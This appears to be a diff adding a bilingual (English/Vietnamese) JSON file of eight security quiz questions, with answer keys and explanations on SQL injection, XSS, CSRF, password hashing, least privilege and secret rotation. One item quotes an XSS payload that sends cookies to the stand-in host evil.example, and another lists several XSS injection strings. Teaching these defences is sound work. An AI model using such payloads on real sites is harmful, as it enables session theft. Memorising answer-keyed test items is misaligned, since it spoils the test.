@@ -1,0 +1,325 @@
+{
+  "area": "security",
+  "questions": [
+    {
+      "id": "q-0130",
+      "version": 1,
+      "area": "security",
+      "skill": "sql-injection",
+      "difficulty": "easy",
+      "level": "junior",
+      "prompt": {
+        "en": "This Flask handler looks up a user by name (the driver is psycopg, whose placeholder is `%s`):\n\n```python\nname = request.args[\"name\"]\ncur.execute(f\"SELECT id, email FROM users WHERE name = '{name}'\")\n```\n\nWhich change fixes the SQL injection at its root?",
+        "vi": "Handler Flask dưới đây tìm user theo tên (driver là psycopg, placeholder là `%s`):\n\n```python\nname = request.args[\"name\"]\ncur.execute(f\"SELECT id, email FROM users WHERE name = '{name}'\")\n```\n\nThay đổi nào sửa tận gốc lỗi SQL injection?"
+      },
+      "options": {
+        "en": [
+          "Build the string with `%` instead: `cur.execute(\"SELECT id, email FROM users WHERE name = '%s'\" % name)`",
+          "Pass `name` as a bound parameter: `cur.execute(\"SELECT id, email FROM users WHERE name = %s\", (name,))`",
+          "Add a JavaScript check to the browser form that rejects any name containing a quote character",
+          "Serve the endpoint only over HTTPS so that the `name` value cannot be tampered with on the way"
+        ],
+        "vi": [
+          "Ghép chuỗi bằng `%` thay cho f-string: `cur.execute(\"SELECT id, email FROM users WHERE name = '%s'\" % name)`",
+          "Truyền `name` dưới dạng tham số bind: `cur.execute(\"SELECT id, email FROM users WHERE name = %s\", (name,))`",
+          "Thêm kiểm tra JavaScript ở form trên trình duyệt để chặn mọi tên có chứa ký tự dấu nháy",
+          "Chỉ phục vụ endpoint qua HTTPS để giá trị `name` không bị sửa đổi trên đường truyền"
+        ]
+      },
+      "answer": "B",
+      "explanation": {
+        "en": "With a bound parameter the driver treats `name` purely as a value, so a quote inside it cannot change the structure of the query. Option A is still string formatting (same bug, different syntax), a browser-side check is skipped by anyone who calls the endpoint directly, and HTTPS only protects data in transit, not how the server uses it.",
+        "vi": "Với tham số bind, driver coi `name` thuần tuý là một giá trị, nên dấu nháy bên trong không thể thay đổi cấu trúc câu truy vấn. Phương án A vẫn là ghép chuỗi (cùng lỗi, khác cú pháp), kiểm tra ở trình duyệt bị bỏ qua khi ai đó gọi thẳng endpoint, còn HTTPS chỉ bảo vệ dữ liệu trên đường truyền chứ không ảnh hưởng cách server dùng nó."
+      },
+      "tags": [
+        "injection",
+        "sql"
+      ],
+      "est_seconds": 60,
+      "source": {
+        "kind": "original",
+        "author": "opus-quiz-author"
+      }
+    },
+    {
+      "id": "q-0131",
+      "version": 1,
+      "area": "security",
+      "skill": "hash-vs-encryption",
+      "difficulty": "easy",
+      "level": "junior",
+      "prompt": {
+        "en": "An app stores two things per user: (1) the password, used only to check logins, and (2) the phone number, which support staff must be able to view. The stored password must not be reversible: even someone holding all of the server's keys must not be able to decrypt it back into the password. Which storage choice meets all of these requirements?",
+        "vi": "Một ứng dụng lưu hai thứ cho mỗi user: (1) mật khẩu, chỉ dùng để kiểm tra khi đăng nhập, và (2) số điện thoại, mà nhân viên hỗ trợ phải xem được. Mật khẩu đã lưu không được đảo ngược: kể cả người nắm mọi khoá của server cũng không thể giải mã nó ra mật khẩu. Cách lưu nào đáp ứng tất cả các yêu cầu trên?"
+      },
+      "options": {
+        "en": [
+          "Encrypt the password with AES, and hash the phone number with bcrypt",
+          "Hash both the password and the phone number with bcrypt",
+          "Encrypt both with AES, keeping the key in a key-management service",
+          "Hash the password with bcrypt, and encrypt the phone number with AES"
+        ],
+        "vi": [
+          "Mã hoá mật khẩu bằng AES, và hash số điện thoại bằng bcrypt",
+          "Hash cả mật khẩu lẫn số điện thoại bằng bcrypt",
+          "Mã hoá cả hai bằng AES, giữ khoá trong dịch vụ quản lý khoá (KMS)",
+          "Hash mật khẩu bằng bcrypt, và mã hoá số điện thoại bằng AES"
+        ]
+      },
+      "answer": "D",
+      "explanation": {
+        "en": "Hashing is one-way, which fits passwords: a login hashes the attempt and compares the results. Encryption is reversible with the key, which is exactly what lets staff read the phone number. Encrypting the password breaks the \"not reversible\" rule, and hashing the phone number makes it impossible to display.",
+        "vi": "Hash là một chiều, hợp với mật khẩu: khi đăng nhập chỉ cần hash lần thử rồi so sánh. Mã hoá thì đảo ngược được bằng khoá, đúng thứ cần để nhân viên đọc được số điện thoại. Mã hoá mật khẩu vi phạm yêu cầu \"không đảo ngược được\", còn hash số điện thoại thì không thể hiển thị lại."
+      },
+      "tags": [
+        "hashing",
+        "encryption"
+      ],
+      "est_seconds": 45,
+      "source": {
+        "kind": "original",
+        "author": "opus-quiz-author"
+      }
+    },
+    {
+      "id": "q-0132",
+      "version": 1,
+      "area": "security",
+      "skill": "xss-stored",
+      "difficulty": "easy",
+      "level": "junior",
+      "prompt": {
+        "en": "A forum shows each comment with this code:\n\n```js\nconst div = document.createElement(\"div\");\ndiv.innerHTML = comment.text; // text comes from other users\nlist.appendChild(div);\n```\n\nAn attacker posts the comment `<img src=x onerror=\"fetch('https://evil.example/?c=' + document.cookie)\">`. What is this vulnerability, and what is the right fix?",
+        "vi": "Một diễn đàn hiển thị từng bình luận bằng đoạn code sau:\n\n```js\nconst div = document.createElement(\"div\");\ndiv.innerHTML = comment.text; // text comes from other users\nlist.appendChild(div);\n```\n\nKẻ tấn công đăng bình luận `<img src=x onerror=\"fetch('https://evil.example/?c=' + document.cookie)\">`. Đây là lỗ hổng gì, và cách sửa đúng là gì?"
+      },
+      "options": {
+        "en": [
+          "Stored XSS; use `div.textContent` instead of `innerHTML`",
+          "CSRF; add an anti-CSRF token to the form used to post comments",
+          "SQL injection; save the comments using parameterized queries",
+          "Clickjacking; send the `X-Frame-Options: DENY` header on every page"
+        ],
+        "vi": [
+          "Stored XSS; dùng `div.textContent` thay vì `innerHTML`",
+          "CSRF; thêm anti-CSRF token vào form dùng để đăng bình luận",
+          "SQL injection; lưu bình luận bằng parameterized query",
+          "Clickjacking; gửi header `X-Frame-Options: DENY` trên mọi trang"
+        ]
+      },
+      "answer": "A",
+      "explanation": {
+        "en": "The comment is stored, then parsed as HTML in other users' browsers, so its `onerror` handler runs as their script: stored XSS. `textContent` inserts it as plain text. An anti-CSRF token, parameterized SQL and frame headers each defend against a different attack and leave the `innerHTML` sink as it is.",
+        "vi": "Bình luận được lưu lại rồi được parse thành HTML trong trình duyệt của user khác, nên handler `onerror` chạy như script của họ: stored XSS. `textContent` chèn nội dung dưới dạng chữ thuần. Anti-CSRF token, SQL có tham số và header chống nhúng frame đều chống loại tấn công khác, không đụng tới chỗ dùng `innerHTML`."
+      },
+      "tags": [
+        "xss",
+        "web"
+      ],
+      "est_seconds": 60,
+      "source": {
+        "kind": "original",
+        "author": "opus-quiz-author"
+      }
+    },
+    {
+      "id": "q-0133",
+      "version": 1,
+      "area": "security",
+      "skill": "csrf",
+      "difficulty": "medium",
+      "level": "mid",
+      "prompt": {
+        "en": "`bank.example` keeps the login session in a cookie set with `Set-Cookie: sid=…; Secure; HttpOnly; SameSite=None`. Money is moved by a normal HTML form that sends `POST /transfer` with the fields `to` and `amount`, and the server only checks that `sid` is a valid session. A logged-in user visits `evil.example`, whose page auto-submits a hidden form to `https://bank.example/transfer`. Which single change on the bank's side stops this attack?",
+        "vi": "`bank.example` giữ phiên đăng nhập trong cookie đặt bằng `Set-Cookie: sid=…; Secure; HttpOnly; SameSite=None`. Việc chuyển tiền dùng một form HTML bình thường gửi `POST /transfer` với các trường `to` và `amount`, và server chỉ kiểm tra `sid` là phiên hợp lệ. Một user đang đăng nhập truy cập `evil.example`, trang này tự động submit một form ẩn tới `https://bank.example/transfer`. Thay đổi đơn lẻ nào phía bank chặn được tấn công này?"
+      },
+      "options": {
+        "en": [
+          "Add a CORS policy whose `Access-Control-Allow-Origin` is only `https://bank.example`",
+          "Encrypt the value of `sid` so the attacker cannot read or forge the session ID",
+          "Put a per-session secret token in the form; reject the transfer if it doesn't match",
+          "Shorten sessions so that they expire automatically after 15 minutes of inactivity"
+        ],
+        "vi": [
+          "Thêm CORS policy có `Access-Control-Allow-Origin` chỉ là `https://bank.example`",
+          "Mã hoá giá trị `sid` để kẻ tấn công không đọc hay giả mạo được session ID",
+          "Đặt token bí mật theo phiên vào form; từ chối chuyển tiền nếu token không khớp",
+          "Rút ngắn phiên để tự động hết hạn sau 15 phút không có hoạt động nào"
+        ]
+      },
+      "answer": "C",
+      "explanation": {
+        "en": "The browser attaches `sid` to the cross-site form post by itself, so the server must check something the attacker's page cannot know: a CSRF token tied to the session, which `evil.example` cannot read because of the same-origin policy. CORS only controls whether scripts may read responses (a plain form post is sent anyway), the attacker never needs to read or forge `sid`, and an idle timeout does not help while the user is active.",
+        "vi": "Trình duyệt tự gắn `sid` vào form post từ site khác, nên server phải kiểm tra thứ mà trang của kẻ tấn công không thể biết: CSRF token gắn với phiên, mà `evil.example` không đọc được do same-origin policy. CORS chỉ quyết định script có được đọc response hay không (form post thường vẫn được gửi đi), kẻ tấn công không cần đọc hay giả mạo `sid`, còn timeout khi không hoạt động chẳng giúp gì khi user đang dùng."
+      },
+      "tags": [
+        "csrf",
+        "cookies"
+      ],
+      "est_seconds": 75,
+      "source": {
+        "kind": "original",
+        "author": "opus-quiz-author"
+      }
+    },
+    {
+      "id": "q-0134",
+      "version": 1,
+      "area": "security",
+      "skill": "password-storage",
+      "difficulty": "medium",
+      "level": "mid",
+      "prompt": {
+        "en": "A service stores passwords as unsalted `sha256(password)`. Assume a future breach in which the attacker steals the database **and** the application's source code and config files, then guesses passwords offline. Which storage scheme makes that offline guessing the most expensive for the attacker?",
+        "vi": "Một service lưu mật khẩu dạng `sha256(password)` không có salt. Giả sử sau này bị xâm nhập: kẻ tấn công lấy được database **và** cả source code lẫn file config của ứng dụng, rồi đoán mật khẩu offline. Cách lưu nào khiến việc đoán offline đó tốn kém nhất cho kẻ tấn công?"
+      },
+      "options": {
+        "en": [
+          "bcrypt or Argon2 with a random per-user salt and a tuned work factor",
+          "Unsalted SHA-512, because its longer output is much harder to brute-force",
+          "`sha256(GLOBAL_SALT + password)`, with one salt constant kept in the source code",
+          "The current SHA-256 hashes, encrypted with AES using a key from the config file"
+        ],
+        "vi": [
+          "bcrypt hoặc Argon2 với salt ngẫu nhiên riêng cho từng user và work factor được tinh chỉnh",
+          "SHA-512 không salt, vì đầu ra dài hơn nên khó brute-force hơn nhiều",
+          "`sha256(GLOBAL_SALT + password)`, với một hằng salt chung đặt trong source code",
+          "Giữ các hash SHA-256 hiện tại, nhưng mã hoá bằng AES với khoá lấy từ file config"
+        ]
+      },
+      "answer": "A",
+      "explanation": {
+        "en": "A slow, salted password hash makes every guess cost real CPU or memory time and forces the attacker to attack each user separately. SHA-512 is as fast as SHA-256, so guessing stays cheap; the global salt is in the stolen code, so one guess can still be tested against all users at once; and the AES key is in the stolen config, so decrypting just gives back plain SHA-256 hashes.",
+        "vi": "Hàm hash mật khẩu chậm và có salt khiến mỗi lần đoán tốn thời gian CPU hoặc bộ nhớ thật, và buộc kẻ tấn công phải tấn công từng user riêng. SHA-512 nhanh không kém SHA-256 nên đoán vẫn rẻ; salt chung nằm trong source code bị lấy nên một lần đoán vẫn thử được cho mọi user cùng lúc; còn khoá AES nằm trong config bị lấy nên giải mã xong lại về hash SHA-256 thường."
+      },
+      "tags": [
+        "passwords",
+        "hashing"
+      ],
+      "est_seconds": 75,
+      "source": {
+        "kind": "original",
+        "author": "opus-quiz-author"
+      }
+    },
+    {
+      "id": "q-0135",
+      "version": 1,
+      "area": "security",
+      "skill": "least-privilege",
+      "difficulty": "medium",
+      "level": "mid",
+      "prompt": {
+        "en": "A reporting service has a SQL injection bug that lets an attacker run arbitrary SQL through its database connection. Today the service connects as the PostgreSQL superuser. The team switches it to a new role that has only `SELECT` on the `orders` and `customers` tables and no other privileges. Through the same bug, which action is **still** possible after the switch?",
+        "vi": "Một service báo cáo có lỗi SQL injection cho phép kẻ tấn công chạy SQL tuỳ ý qua kết nối database của nó. Hiện service kết nối bằng superuser của PostgreSQL. Nhóm chuyển nó sang một role mới chỉ có quyền `SELECT` trên hai bảng `orders` và `customers`, không có quyền nào khác. Qua cùng lỗi đó, hành động nào **vẫn** làm được sau khi chuyển?"
+      },
+      "options": {
+        "en": [
+          "Reading the password hashes stored in the `users` table",
+          "Zeroing order totals with `UPDATE orders SET total = 0`",
+          "Dropping the `customers` table with `DROP TABLE customers`",
+          "Reading every row in the `orders` and `customers` tables"
+        ],
+        "vi": [
+          "Đọc các password hash lưu trong bảng `users`",
+          "Xoá tổng tiền đơn hàng bằng `UPDATE orders SET total = 0`",
+          "Xoá bảng `customers` bằng `DROP TABLE customers`",
+          "Đọc mọi dòng trong hai bảng `orders` và `customers`"
+        ]
+      },
+      "answer": "D",
+      "explanation": {
+        "en": "Least privilege shrinks the damage to exactly what the role is granted: `SELECT` on `orders` and `customers`, so the attacker can still read all of those rows. Reading `users`, running `UPDATE` and dropping a table all need privileges the role lacks; the injection itself still has to be fixed with parameterized queries.",
+        "vi": "Least privilege thu hẹp thiệt hại về đúng những gì role được cấp: `SELECT` trên `orders` và `customers`, nên kẻ tấn công vẫn đọc được mọi dòng của hai bảng đó. Đọc `users`, chạy `UPDATE` hay drop bảng đều cần quyền mà role không có; bản thân lỗi injection vẫn phải sửa bằng parameterized query."
+      },
+      "tags": [
+        "least-privilege",
+        "access-control"
+      ],
+      "est_seconds": 75,
+      "source": {
+        "kind": "original",
+        "author": "opus-quiz-author"
+      }
+    },
+    {
+      "id": "q-0136",
+      "version": 1,
+      "area": "security",
+      "skill": "xss-output-context",
+      "difficulty": "hard",
+      "level": "senior",
+      "prompt": {
+        "en": "A profile page builds the link to a user's website like this (`html.escape` turns `&`, `<`, `>`, `\"` and `'` into HTML entities):\n\n```python\nimport html\n\ndef website_link(url: str) -> str:\n    return f'<a href=\"{html.escape(url)}\">Website</a>'\n```\n\nThe page sends no Content-Security-Policy. A visitor clicks the link on an attacker's profile. Which stored `url` value makes the visitor's browser run the attacker's JavaScript?",
+        "vi": "Trang hồ sơ tạo link tới website của user như sau (`html.escape` đổi `&`, `<`, `>`, `\"` và `'` thành HTML entity):\n\n```python\nimport html\n\ndef website_link(url: str) -> str:\n    return f'<a href=\"{html.escape(url)}\">Website</a>'\n```\n\nTrang không gửi Content-Security-Policy. Một người xem click vào link trên hồ sơ của kẻ tấn công. Giá trị `url` đã lưu nào khiến trình duyệt của người xem chạy JavaScript của kẻ tấn công?"
+      },
+      "options": {
+        "en": [
+          "`\"><script>alert(document.cookie)</script>`",
+          "`javascript:alert(document.cookie)`",
+          "`\" onclick=\"alert(document.cookie)`",
+          "`<img src=x onerror=alert(document.cookie)>`"
+        ],
+        "vi": [
+          "`\"><script>alert(document.cookie)</script>`",
+          "`javascript:alert(document.cookie)`",
+          "`\" onclick=\"alert(document.cookie)`",
+          "`<img src=x onerror=alert(document.cookie)>`"
+        ]
+      },
+      "answer": "B",
+      "explanation": {
+        "en": "`html.escape` only stops the value from breaking out of the attribute; inside `href` the browser still runs a `javascript:` URL when the link is clicked, and that string has no character that gets escaped. The other three need `\"` or `<`, which become entities and stay inert text inside the attribute; the fix is to also validate the scheme and allow only `http:`/`https:` URLs.",
+        "vi": "`html.escape` chỉ ngăn giá trị thoát ra khỏi attribute; bên trong `href`, trình duyệt vẫn chạy URL `javascript:` khi link được click, và chuỗi đó không có ký tự nào bị escape. Ba phương án còn lại cần `\"` hoặc `<`, vốn bị đổi thành entity và chỉ là chữ vô hại trong attribute; cách sửa là kiểm tra thêm scheme, chỉ cho phép URL `http:`/`https:`."
+      },
+      "tags": [
+        "xss",
+        "output-encoding"
+      ],
+      "est_seconds": 135,
+      "source": {
+        "kind": "original",
+        "author": "opus-quiz-author"
+      }
+    },
+    {
+      "id": "q-0137",
+      "version": 1,
+      "area": "security",
+      "skill": "secret-rotation",
+      "difficulty": "hard",
+      "level": "senior",
+      "prompt": {
+        "en": "Twenty app instances read the database password from a secret manager at startup and keep opening new database connections all day. The password must be rotated, and the requirement is that no instance ever fails to log in to the database during the rotation. Which procedure meets this requirement?",
+        "vi": "Hai mươi instance ứng dụng đọc mật khẩu database từ secret manager lúc khởi động và mở kết nối database mới suốt cả ngày. Cần rotate mật khẩu này, với yêu cầu không instance nào bị đăng nhập database thất bại trong lúc rotate. Quy trình nào đáp ứng yêu cầu này?"
+      },
+      "options": {
+        "en": [
+          "Update the password in both the database and the secret manager, then restart the instances one by one",
+          "Write the new password to the secret manager, restart all instances, then change it in the database",
+          "Add a second credential that works alongside the old, switch all instances to it, then revoke the old",
+          "Rotate the secret manager's encryption key, so the stored password gets re-encrypted under a brand-new key"
+        ],
+        "vi": [
+          "Đổi mật khẩu ở cả database lẫn secret manager, rồi restart lần lượt từng instance",
+          "Ghi mật khẩu mới vào secret manager, restart mọi instance, rồi mới đổi mật khẩu trong database",
+          "Thêm credential thứ hai dùng song song với cái cũ, chuyển mọi instance sang nó, rồi thu hồi cái cũ",
+          "Rotate khoá mã hoá của secret manager, để mật khẩu đang lưu được mã hoá lại bằng khoá mới"
+        ]
+      },
+      "answer": "C",
+      "explanation": {
+        "en": "During a rollout some instances hold the old secret and some the new one, so the database must accept both at once; overlapping credentials make that possible, and the old one is revoked only after nothing uses it. Changing the database first breaks instances not yet restarted, publishing the new value first breaks instances already restarted, and re-encrypting under a new key leaves the actual password unchanged.",
+        "vi": "Trong lúc triển khai, có instance giữ secret cũ và có instance giữ secret mới, nên database phải chấp nhận cả hai cùng lúc; credential chồng lấn cho phép điều đó, và cái cũ chỉ bị thu hồi khi không còn ai dùng. Đổi ở database trước làm hỏng các instance chưa restart, đăng giá trị mới trước làm hỏng các instance đã restart, còn mã hoá lại bằng khoá mới thì mật khẩu thật vẫn không đổi."
+      },
+      "tags": [
+        "secrets",
+        "rotation"
+      ],
+      "est_seconds": 120,
+      "source": {
+        "kind": "original",
+        "author": "opus-quiz-author"
+      }
+    }
+  ]
+}
